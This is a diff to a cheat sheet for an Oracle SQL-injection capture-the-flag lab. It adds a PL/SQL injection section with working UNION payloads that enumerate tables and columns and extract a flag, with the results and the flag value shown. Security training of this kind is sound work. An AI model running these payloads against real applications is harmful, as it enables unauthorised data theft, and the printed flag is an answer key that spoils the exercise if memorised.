@@ -63,7 +63,7 @@ WHERE table_name NOT IN ('USERS','STUDENTS','COURSES','ENROLLMENTS','AUDIT_LOGS'
 AND ROWNUM<=5 AND '1'='1
 
 -- Target tables of interest for CTF flags and configurations:
--- FLAGS, AUDIT_LOGS, CONFIG_STORE, ADMIN_SECRETS, FAKE_FLAGS, SYSTEM_HINTS, FLAG_ARCHIVE
+-- FLAGS, AUDIT_LOGS, CONFIG_STORE, ADMIN_SECRETS, FAKE_FLAGS, SYSTEM_HINTS, FLAG_ARCHIVE, PLSQL_VAULT
 ```
 
 ---
@@ -142,19 +142,51 @@ WHERE config_key='app_version' AND '1'='1
 
 ---
 
-## 8. Decoy Table & Honeypot Warnings
+## 8. PL/SQL Injection – Flag 4 (course_lookup.php)
+
+`FN_COURSE_LOOKUP` runs `SELECT course_name FROM COURSES WHERE course_code = '<input>'` with `EXECUTE IMMEDIATE ... INTO` one variable. The payload goes in `?code=`, the query has one VARCHAR2 column, and it must return exactly one row.
+
+```sql
+-- Confirm the injection: a lone quote breaks the dynamic SQL, a closed one works
+DBS401'
+-- Result: Lookup error.
+zzz' OR course_code='DBS401
+-- Result: the DBS401 course name
+
+-- Find the table (one row at a time, so filter instead of listing)
+zzz' UNION SELECT table_name FROM USER_TABLES WHERE table_name LIKE '%VAULT%'--
+-- Result: PLSQL_VAULT
+
+-- List columns or labels in a single row with LISTAGG
+zzz' UNION SELECT LISTAGG(column_name,',') WITHIN GROUP (ORDER BY column_id) FROM USER_TAB_COLUMNS WHERE table_name='PLSQL_VAULT'--
+zzz' UNION SELECT LISTAGG(label,',') WITHIN GROUP (ORDER BY label) FROM PLSQL_VAULT--
+-- Result: CHALLENGE_4,DECOY
+
+-- Without a filter the decoy row makes two rows
+zzz' UNION SELECT secret_flag FROM PLSQL_VAULT--
+-- Result: Ambiguous result (more than one row).
+
+-- Filter to the real row
+zzz' UNION SELECT secret_flag FROM PLSQL_VAULT WHERE label='CHALLENGE_4'--
+-- Result: DBS401{PL5QL_1nj3ct10n_D3f1n3r}
+```
+
+---
+
+## 9. Decoy Table & Honeypot Warnings
 
 | Table / Key | Type | Description / Content |
 |:---|:---|:---|
 | `FLAG_ARCHIVE` | Decoy Table | Contains fake flag `DBS401{FAKE_archived_flag_123}` |
 | `FAKE_FLAGS` | Decoy Table | Contains honeypot entries designed to trap naive queries |
 | `FL_DECOY_B` in `FLAGS` | Decoy Row | Contains an active row with arbitrary base64 characters |
+| `DECOY` in `PLSQL_VAULT` | Decoy Row | Fake flag that also makes an unfiltered `UNION` return two rows |
 | `sys_beta_marker` in `CONFIG_STORE` | Decoy Key | Misleading base64 string mimicking real flag fragment |
 | `oracle_flag_3_backup` in `ADMIN_SECRETS` | Decoy Key | Traps blind SQL injection attempts on `secret_check.php` |
 
 ---
 
-## 9. Oracle-Specific Functions & Expressions
+## 10. Oracle-Specific Functions & Expressions
 
 ```sql
 -- String concatenation (Oracle uses '||', not CONCAT() like MySQL)
@@ -174,7 +206,7 @@ SYS_CONTEXT('USERENV','IP_ADDRESS')     -- Client IP address
 
 ---
 
-## 10. Row Limitation (ROWNUM vs LIMIT)
+## 11. Row Limitation (ROWNUM vs LIMIT)
 
 ```sql
 -- Oracle does not support MySQL LIMIT syntax. Use ROWNUM in the WHERE clause:
@@ -192,7 +224,7 @@ SELECT * FROM USERS ORDER BY user_id FETCH FIRST 5 ROWS ONLY;
 
 ---
 
-## 11. Flag Decode Summary Table
+## 12. Flag Decode Summary Table
 
 | Extracted Value | Decoding Routine | Output Result |
 |:---|:---|:---|
@@ -203,7 +235,7 @@ SELECT * FROM USERS ORDER BY user_id FETCH FIRST 5 ROWS ONLY;
 
 ---
 
-## 12. Lab CLI & Tooling Commands
+## 13. Lab CLI & Tooling Commands
 
 ```bash
 # Decode Hex string
